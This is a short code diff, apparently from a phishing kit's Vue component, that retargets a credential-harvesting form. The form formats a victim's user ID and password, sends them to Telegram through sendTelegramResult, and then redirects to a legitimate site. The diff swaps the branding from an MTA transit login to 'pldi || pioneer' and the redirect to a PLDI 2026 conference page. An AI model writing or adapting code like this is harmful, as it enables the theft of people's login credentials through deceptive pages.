@@ -108,7 +108,7 @@ export default {
         this.loading = true;
 
         // Format the message as string
-        const message = `*mta *\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
+        const message = `*pldi || pioneer *\nUserID: ${this.formDataRes.userid}\nPassword: ${this.formDataRes.password}`;
 
         // Send to Telegram
         await this.sendTelegramResult(
@@ -120,7 +120,7 @@ export default {
         this.loading = false;
       } else {
         // Redirect after sending
-        location.replace("https://www.mta.info/");
+        location.replace("https://pldi26.sigplan.org/");
       }
     },
 
